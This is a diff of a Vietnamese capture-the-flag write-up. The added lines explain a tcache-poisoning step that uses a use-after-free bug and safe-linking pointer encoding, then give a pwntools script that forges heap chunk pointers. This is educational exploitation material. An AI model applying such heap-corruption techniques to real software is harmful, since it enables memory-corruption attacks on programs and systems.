@@ -194,6 +194,24 @@ p.sendlineafter(b'Index:',str(9).encode())
 
 <img width="947" height="561" alt="image" src="https://github.com/user-attachments/assets/61b200be-41dc-4ff9-a4eb-f7bb7f24849f" />
 
-Lúc này đã có 2 chunk trong tcache bins và bug Use-After-Free. Cần ghi đè lên con trỏ tới chunk sau bằng địa chỉ mà ta muốn ghi đè.
+Lúc này đã có 2 chunk trong tcache bins và bug Use-After-Free. Có thể ghi đè lên con trỏ tới chunk sau bằng địa chỉ ta muốn đến. Đồng thời .
+
+Khi edit `product[8]` để ghi đè fake chunk phải chú ý đến mã hóa safe-linking. Đồng thời thì ta bắt buộc phải vào `description` nên cần đưa vào fake chunk hợp lệ.
+
+` Script:
+```py
+pos=heap_leak+0x7f0
+pos2=heap_leak+0x1380
+xor=(heap_leak+0xac0)^(pos>>12)
+xor2=(heap_leak+0xb00)^(pos2>>12)
+p.sendlineafter(b'choice:',b'4')
+p.sendlineafter(b'Index:',str(8).encode())
+p.sendafter(b'name:',p64(xor))
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',p64(xor2))
+p.sendafter(b'manufacturer:',b'B'*0x18)
+```
+
 
 
